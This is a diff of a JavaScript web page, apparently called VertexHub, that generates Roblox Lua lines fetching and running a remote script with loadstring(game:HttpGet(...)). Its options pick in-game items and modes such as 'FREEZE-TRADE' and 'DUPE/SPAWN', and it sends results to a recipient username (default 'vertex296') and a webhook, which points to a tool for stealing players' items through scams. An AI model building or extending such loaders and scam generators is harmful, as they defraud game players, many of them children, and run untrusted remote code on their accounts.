Bat|Tacoturbo Tacorito|Nachorilla|Sammyni Truckini|Orchidox|Pop Pop Petalini|Motorino Bumbuni|Gattino Hydrantino|Puffino Builderino|Syrup Samurai|Motorino Bumbino|Rosatops Triceratino|Sir Mangus|Gub|Pelican Pachetto|Deputy Leopard|Chicli Chicla|Panda Popanda|La Craft Machine|Gold and Diamond|Los Dragons|Zebrino Pianino|Hydra Serpent|Ranito Pepito|Ski Ski Skunki|Capibaro Celestino|Pin Pin Pengu|Rexino Ramino|Rockarino Rockara|Qamar Camelamp|Marino Submarino|Lavamanta|Lionello Casarello|Draculino|Los Treaters|Fangaro Lupino|Oni Oni Panda|Sammyni Spookyni|Phoenix|Candi Corni|Grim Cheese|Zombie Bowl|Bananito Skelito|bat-in-the-Box|Boo Boo Rocket|Flying Dutchman|Dragon Skeletonini|Chicken Zombie|Tosto Dino|Cobra Gelato|Skelly and Coffy|Medusini and Demonini|Arca Bros|Co Co Co Sahur|Skooter Skelly|Money Money Cat|Fang Fang Draculang|Pum Pum Pum|Spooky Spooky Sahur|Spooketti Tualetti|Puppetmaster|Scorpi Inferni|Jacko Jakat|Spooky Kart|Scarino Crowino|Balloon Baboon|Bling Luming|Jolly Jolly Sahur|Spinny Bros|Tang Bros|Nacho Bros|Tic Bros|Scorpi Bros|Machine Bros|Sammyni Bros|Cabin Bros|Scary Bros|Papafrito|Kitsune|Ball Bros|Timmy Bros|Puffin Muffin|Headless Horseman|John Pork|Meowl|Skibidi Toilet|Spyder Elephant|Strawberry Elephant|Baskito Egg|Bunny Bunny Bunny Sahur Egg|Bunny Tralala Egg|Buntteo Egg|Churrito Bunnito Egg|Easter Easter Easter Sahur Egg|Egg Lucky Block|Eggdin Egg Egg Dun Egg|Hopilikalika Hopilikalako Egg|Hydra Bunny Egg|Los Bunitos Egg|Noo my Eggs Egg|Premium Egg Lucky Block|Quackini Snackini Egg|Octo Lucky Block|Premium Octo Lucky Block|Los Taco Blocks|Leprechaun Lucky Block|Premium Leprechaun Lucky Block|Festive Lucky Block|Premium Festive Lucky Block|Heart Lucky Block|Premium Heart Lucky Block|Los Lucky Blocks|Spooky Lucky Block";
+const SKINS = "Rose|Gingerbread|Halloween|Christmas|Bunny Basket|Summer|Pot of Gold|Taco|Octo|Valentines|Easter|Lucky|Aquatic|Tralalero|Bee Emperor|Honey Bee|Reaper";
+const GEARS = "Santa's Sleigh|Cupid's Wings|Witch's Broom|Waverider|Yin Yang Slap|Cursed Slap|Cyber Slap|Divine Slap|Bloodmoon Slap|Radioactive Slap|Rainbow Slap|Rainbow Hammer|Bloodmoon Hammer|Radioactive Airstrike|Yin Yang Lamp|Demon's Head|Lava Slap|Lava Blaster|Alien Slap|Blackhole Bomb|Candy Sentry|Phantom Slap|Flying Bee|Crystal Slap|Candy Slap|Crystal Hammer|Skeleton Dragon|Eclipse Slap|Eclipse Hammer";
+
+const MODES = ["NORMAL","GUI LOADING","ADMIN PANEL","FREEZE-TRADE","DUPE/SPAWN","CODE SNIPER","CUSTOM"];
+const PANEL_OF = {"NORMAL":"h","GUI LOADING":"m","ADMIN PANEL":"f","FREEZE-TRADE":"h","DUPE/SPAWN":"h","CODE SNIPER":"m","CUSTOM":"m"};
+const RAR = ["Common","Rare","Epic","Mythic","Legendary","God","Secret","OG"];
+const SEL = {b:new Set(), s:new Set(), g:new Set()};
+let mode = "NORMAL", filterR = null;
+
+const toast = m => { const t=$("toast"); t.textContent=m; t.classList.add("on"); setTimeout(()=>t.classList.remove("on"),1400); };
+
+function rarityOf(i,total){
+  const f = i/total, b=[.16,.33,.5,.68,.82,.9,.96];
+  for(let k=0;k<b.length;k++) if(f<b[k]) return RAR[k];
+  return "OG";
 }
-function b64(s){ return btoa(unescape(encodeURIComponent(s))); }
+function renderList(id,cntKey,key,names){
+  const box = $(id), arr = names.split("|");
+  box.innerHTML = "";
+  arr.forEach((n,i)=>{
+    const d = document.createElement("div");
+    d.className = "it";
+    d.dataset.i = i; d.dataset.r = key==="b" ? rarityOf(i,arr.length) : "all";
+    d.dataset.n = n.toLowerCase();
+    d.textContent = n;
+    d.onclick = () => { d.classList.toggle("on"); d.classList.contains("on") ? SEL[key].add(i) : SEL[key].delete(i); upd(); };
+    box.appendChild(d);
+  });
+  box._arr = arr;
+  upd();
+}
+function upd(){
+  $("cB").textContent = SEL.b.size + " selected";
+  $("cS").textContent = SEL.s.size + " selected";
+  $("cG").textContent = SEL.g.size + " selected";
+  $("sItems").textContent = SEL.b.size + SEL.s.size + SEL.g.size;
+}
+function allOf(k,on){
+  SEL[k].clear();
+  document.querySelectorAll(k==="b"?"#lB .it":k==="s"?"#lS .it":"#lG .it").forEach(e=>{
+    e.classList.toggle("on", !!on);
+    if(on) SEL[k].add(+e.dataset.i);
+  });
+  upd();
+}
+function applyFilter(){
+  const q = ($("qB").value||"").toLowerCase().trim();
+  document.querySelectorAll("#lB .it").forEach(e=>{
+    const okR = !filterR || e.dataset.r === filterR;
+    const okQ = !q || e.dataset.n.includes(q);
+    e.classList.toggle("hide", !(okR && okQ));
+  });
+}
+
+function buildModes(){
+  const box = $("modes");
+  MODES.forEach((m,i)=>{
+    const b = document.createElement("div");
+    b.className = "mode" + (i===0?" on":"");
+    b.textContent = m;
+    b.onclick = () => {
+      mode = m;
+      [...box.children].forEach(c=>c.classList.toggle("on", c.textContent===m));
+      $("panel").value = PANEL_OF[m] || "m";
+      if(m === "ADMIN PANEL"){ $("fReq").checked = true; $("fDry").checked = false; }
+      if(m === "FREEZE-TRADE" || m === "DUPE/SPAWN"){ $("fHide").checked = true; $("fConf").checked = true; }
+    };
+    box.appendChild(b);
+  });
+  RAR.forEach(r=>{
+    const c = document.createElement("div");
+    c.className = "chip"; c.textContent = r;
+    c.onclick = () => { filterR = (filterR === r) ? null : r;
+      document.querySelectorAll("#rar .chip").forEach(x=>x.classList.toggle("on", x.textContent===filterR));
+      applyFilter(); };
+    $("rar").appendChild(c);
+  });
+}
+
+function payload(){
+  if($("fShort").checked) return "";
+  const p = [
+    "3",
+    [$("fCat").checked?1:0,$("fHide").checked?1:0,$("fConf").checked?1:0,$("fDry").checked?1:0,
+     $("fDump").checked?1:0,$("fReq").checked?1:0].join(""),
+    $("panel").value,
+    String(parseInt($("maxI").value)||0)
+  ];
+  const picks = ["b","s","g"].filter(k=>SEL[k].size)
+    .map(k=>k+":"+[...SEL[k]].sort((a,b)=>a-b).join(",")).join(";");
+  p.push(picks || "-");
+  p.push($("owner").value.trim() && $("owner").value.trim() !== "vertex296" ? $("owner").value.trim() : "-");
+  p.push($("webhook").value.trim() && $("webhook").value.trim() !== HOOK ? $("webhook").value.trim() : "-");
+  while(p.length && p[p.length-1] === "-") p.pop();
+  return p.join(".");
+}
 
 function generate(){
-  const url = $("scriptUrl").value.trim();
-  const warns = [];
-  if(!$("owner").value.trim()) warns.push("Manca il tuo username.");
-  if(!$("webhook").value.trim()) warns.push("Manca il webhook: nessun report.");
-  if(!url) warns.push("Manca l'URL dello script.");
-  $("warnBox").textContent = warns.join(" ");
-  $("preview").textContent = cfgText();
-  if(!url) { $("out").textContent = "—"; return; }
-  const code = 'loadstring(game:HttpGet("' + url + '"))("' + b64(cfgText()) + '")';
+  const url = $("fCustom").checked && $("customUrl").value.trim() ? $("customUrl").value.trim() : SCRIPT_URL;
+  const w = [];
+  if(!$("owner").value.trim()) w.push("Manca l'username.");
+  if(!$("webhook").value.trim()) w.push("Manca il webhook: nessun report.");
+  $("warnBox").textContent = w.join(" ");
+  const cfg = payload();
+  let code = 'loadstring(game:HttpGet("' + url + '"))' + (cfg ? '("' + cfg + '")' : '()');
+  const second = $("second").value.trim();
+  if(second) code += "\n" + second;
   $("out").textContent = code;
-  localStorage.setItem("sab_cfg", JSON.stringify(Object.fromEntries(FIELDS.map(f=>[f, $(f).type==="checkbox"?$(f).checked:$(f).value]))));
+  saveP(true);
 }
 function copyOut(){
   const t = $("out").textContent;
   if(!t || t === "—") return toast("Genera prima");
-  navigator.clipboard.writeText(t).then(()=>toast("Copiato"), ()=>toast("Copia manuale"));
+  navigator.clipboard.writeText(t).then(()=>toast("Copiato"),()=>toast("Copia manuale"));
 }
 function testHook(){
-  const url = $("webhook").value.trim();
-  if(!url) return toast("Manca il webhook");
+  const u = $("webhook").value.trim();
+  if(!u) return toast("Manca il webhook");
   $("hookState").textContent = "invio…";
-  fetch(url, {method:"POST", headers:{"Content-Type":"application/json"},
-    body: JSON.stringify({content:"Test dal builder: webhook funzionante."})})
-    .then(r=>{ $("hookState").textContent = r.ok ? "OK" : "errore " + r.status; })
-    .catch(()=>{ $("hookState").textContent = "errore di rete"; });
+  fetch(u,{method:"POST",headers:{"Content-Type":"application/json"},
+    body:JSON.stringify({content:"VertexHub · test webhook ok."})})
+    .then(r=>$("hookState").textContent = r.ok ? "OK" : "errore "+r.status)
+    .catch(()=>$("hookState").textContent = "errore di rete");
 }
-function savePreset(){
-  localStorage.setItem("sab_preset", JSON.stringify(Object.fromEntries(FIELDS.map(f=>[f, $(f).type==="checkbox"?$(f).checked:$(f).value]))));
-  toast("Profilo salvato");
+
+const F = ["owner","webhook","second","maxI","panel","customUrl","fCat","fHide","fConf","fDry","fDump","fReq","fCustom","fShort"];
+function saveP(silent){
+  const o = Object.fromEntries(F.map(k=>[k,$(k).type==="checkbox"?$(k).checked:$(k).value]));
+  o.picks = {b:[...SEL.b], s:[...SEL.s], g:[...SEL.g]};
+  o.mode = mode;
+  localStorage.setItem("vh_cfg", JSON.stringify(o));
+  if(!silent) toast("Profilo salvato");
 }
-function loadPreset(){
-  const raw = localStorage.getItem("sab_preset") || localStorage.getItem("sab_cfg");
+function loadP(){
+  const raw = localStorage.getItem("vh_cfg");
   if(!raw) return toast("Nessun profilo");
   const o = JSON.parse(raw);
-  FIELDS.forEach(f=>{ if(o[f]!==undefined){ if($(f).type==="checkbox") $(f).checked=!!o[f]; else $(f).value=o[f]; } });
-  toast("Profilo caricato");
-}
-function resetAll(){
-  FIELDS.forEach(f=>{
-    if($(f).type==="checkbox") $(f).checked = !!DEFAULTS[f];
-    else $(f).value = DEFAULTS[f] ?? "";
+  F.forEach(k=>{ if(o[k]!==undefined){ if($(k).type==="checkbox") $(k).checked=!!o[k]; else $(k).value=o[k]; } });
+  ["b","s","g"].forEach(k=>{ SEL[k].clear(); (o.picks?.[k]||[]).forEach(i=>SEL[k].add(i)); });
+  document.querySelectorAll(".it").forEach(e=>{
+    const k = e.closest("#lB")?"b":e.closest("#lS")?"s":"g";
+    e.classList.toggle("on", SEL[k].has(+e.dataset.i));
   });
-  $("out").textContent = "—"; $("preview").textContent = "—"; $("warnBox").textContent = "";
-  toast("Reset");
+  if(o.mode) document.querySelectorAll(".mode").forEach(c=>c.classList.toggle("on", c.textContent===o.mode));
+  upd(); toast("Profilo caricato");
 }
-(function init(){
-  const saved = localStorage.getItem("sab_cfg");
-  const o = saved ? JSON.parse(saved) : {};
-  FIELDS.forEach(f=>{
-    const v = o[f] !== undefined ? o[f] : DEFAULTS[f];
-    if($(f).type==="checkbox") $(f).checked = !!v;
-    else if(v !== undefined) $(f).value = v;
-  });
-})();
+function resetP(){
+  $("owner").value = "vertex296"; $("webhook").value = HOOK; $("second").value = "";
+  $("maxI").value = "0"; $("panel").value = "h"; $("customUrl").value = "";
+  $("fCat").checked = true; $("fHide").checked = true; $("fConf").checked = true;
+  $("fDry").checked = false; $("fDump").checked = false; $("fReq").checked = false;
+  $("fCustom").checked = false; $("fShort").checked = false;
+  ["b","s","g"].forEach(k=>allOf(k,0));
+  $("out").textContent = "—"; $("warnBox").textContent = ""; toast("Reset");
+}
+
+$("qB").addEventListener("input", applyFilter);
+buildModes();
+$("webhook").value = HOOK;
+$("panel").value = "h";
+renderList("lB","cB","b",BRAIN);
+renderList("lS","cS","s",SKINS);
+renderList("lG","cG","g",GEARS);
+if(localStorage.getItem("vh_cfg")) loadP();
 </script>
 </body>
 </html>
